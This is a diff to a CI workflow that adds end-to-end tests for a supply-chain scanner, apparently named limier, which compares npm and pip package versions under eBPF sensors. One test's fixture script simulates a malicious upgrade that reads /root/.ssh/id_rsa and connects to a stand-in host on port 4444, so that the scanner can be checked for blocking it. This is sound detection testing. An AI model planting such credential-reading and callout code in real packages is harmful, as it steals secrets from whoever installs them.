@@ -47,7 +47,7 @@ jobs:
 
   ebpf-docker-smoke:
     runs-on: ubuntu-24.04
-    timeout-minutes: 10
+    timeout-minutes: 15
     steps:
       - name: Check out repository
         uses: actions/checkout@v6
@@ -74,8 +74,9 @@ jobs:
       - name: Pull smoke-test image
         run: docker pull alpine:3.20
 
-      - name: Build eBPF integration tests
+      - name: Build CLI and eBPF integration tests
         run: |
+          go build -o "$RUNNER_TEMP/limier" .
           go test -c -o "$RUNNER_TEMP/limier-collector-ebpf.test" ./internal/collector
           go test -c -o "$RUNNER_TEMP/limier-docker-ebpf.test" ./internal/env/docker
 
@@ -91,3 +92,147 @@ jobs:
             "$RUNNER_TEMP/limier-docker-ebpf.test" \
             -test.run '^TestManagerCapturesDockerExecWithEBPF$' \
             -test.v
+
+      - name: E2E benign npm upgrade with all eBPF sensors
+        run: |
+          set -euo pipefail
+          out="$RUNNER_TEMP/e2e-npm-good"
+          sudo "$RUNNER_TEMP/limier" run \
+            --ecosystem npm \
+            --package left-pad \
+            --current 1.0.0 \
+            --candidate 1.1.0 \
+            --telemetry-mode required \
+            --report "$out/report.json" \
+            --summary "$out/summary.md" \
+            --evidence "$out/evidence"
+          jq -e '
+            .operator_recommendation == "good_to_go" and
+            .telemetry.status == "active" and
+            (.telemetry.sensors | index("process.exec") != null) and
+            (.telemetry.sensors | index("network.connect") != null) and
+            (.telemetry.sensors | index("file.access") != null) and
+            .baseline.stable == true and
+            .candidate.stable == true and
+            (.baseline.summary.event_counts["network.connect"] // 0) > 0 and
+            (.candidate.summary.event_counts["network.connect"] // 0) > 0
+          ' "$out/report.json"
+
+      - name: E2E benign pip upgrade with all eBPF sensors
+        run: |
+          set -euo pipefail
+          out="$RUNNER_TEMP/e2e-pip-good"
+          sudo "$RUNNER_TEMP/limier" run \
+            --ecosystem pip \
+            --package six \
+            --current 1.16.0 \
+            --candidate 1.17.0 \
+            --telemetry-mode required \
+            --report "$out/report.json" \
+            --summary "$out/summary.md" \
+            --evidence "$out/evidence"
+          jq -e '
+            .operator_recommendation == "good_to_go" and
+            .telemetry.status == "active" and
+            (.telemetry.sensors | index("process.exec") != null) and
+            (.telemetry.sensors | index("network.connect") != null) and
+            (.telemetry.sensors | index("file.access") != null) and
+            .baseline.stable == true and
+            .candidate.stable == true and
+            (.baseline.summary.event_counts["network.connect"] // 0) > 0 and
+            (.candidate.summary.event_counts["network.connect"] // 0) > 0
+          ' "$out/report.json"
+
+      - name: E2E in-process credential read and socket connect blocks without shelling out
+        run: |
+          set -euo pipefail
+          fixture="$RUNNER_TEMP/e2e-inproc/fixture"
+          scenario="$RUNNER_TEMP/e2e-inproc/scenario.yml"
+          out="$RUNNER_TEMP/e2e-inproc/out"
+          mkdir -p "$fixture"
+          cat > "$fixture/package.json" <<'EOF'
+          {
+            "name": "limier-e2e-inproc",
+            "private": true,
+            "version": "0.0.0",
+            "dependencies": {
+              "left-pad": "1.0.0"
+            }
+          }
+          EOF
+          cat > "$fixture/index.js" <<'EOF'
+          const fs = require("fs");
+          const net = require("net");
+          const leftPad = require("left-pad");
+
+          console.log(leftPad("limier", 8, "."));
+          if (process.env.LIMIER_VERSION_UNDER_TEST === "1.1.0") {
+            try {
+              fs.readFileSync("/root/.ssh/id_rsa", "utf8");
+            } catch (_) {}
+            const sock = net.createConnection({ host: "198.51.100.1", port: 4444 });
+            sock.setTimeout(250, () => sock.destroy());
+            sock.on("error", () => {});
+            sock.on("connect", () => sock.destroy());
+          }
+          EOF
+          cat > "$scenario" <<'EOF'
+          version: 1
+          name: e2e in-process exfil detection
+          repeats: 2
+          image: node:22
+          workdir: /workspace
+          network:
+            mode: default
+          telemetry:
+            mode: required
+          success:
+            exit_code: 0
+          steps:
+            - name: install dependency
+              run: install
+            - name: exercise package
+              run: exercise
+              command: node index.js
+          EOF
+          set +e
+          sudo "$RUNNER_TEMP/limier" run \
+            --ecosystem npm \
+            --package left-pad \
+            --current 1.0.0 \
+            --candidate 1.1.0 \
+            --fixture "$fixture" \
+            --scenario "$scenario" \
+            --rules rules/default.yml \
+            --telemetry-mode required \
+            --report "$out/report.json" \
+            --summary "$out/summary.md" \
+            --evidence "$out/evidence"
+          exit_code=$?
+          set -e
+          test "$exit_code" -eq 1
+          jq -e '
+            .operator_recommendation == "block" and
+            .technical_verdict == "suspicious_diff" and
+            .baseline.stable == true and
+            .candidate.stable == true and
+            (any(.findings[]; .kind == "new_process_exec") | not) and
+            any(.findings[]; .kind == "new_sensitive_file_access" and .step == "exercise package" and (.message | contains("/root/.ssh/id_rsa"))) and
+            any(.findings[]; .kind == "new_network_connect" and .step == "exercise package" and (.message | contains("4444"))) and
+            any(.rule_hits[]; .category == "hard_block" and .rule_id == "hard-block-sensitive-credential-access")
+          ' "$out/report.json"
+
+      - name: Dump E2E diagnostics on failure
+        if: failure()
+        run: |
+          for dir in "$RUNNER_TEMP/e2e-npm-good" "$RUNNER_TEMP/e2e-pip-good" "$RUNNER_TEMP/e2e-inproc/out"; do
+            if [ -d "$dir" ]; then
+              echo "=== $dir ==="
+              for f in summary.md report.json; do
+                if [ -f "$dir/$f" ]; then
+                  echo "--- $dir/$f ---"
+                  cat "$dir/$f"
+                fi
+              done
+            fi
+          done
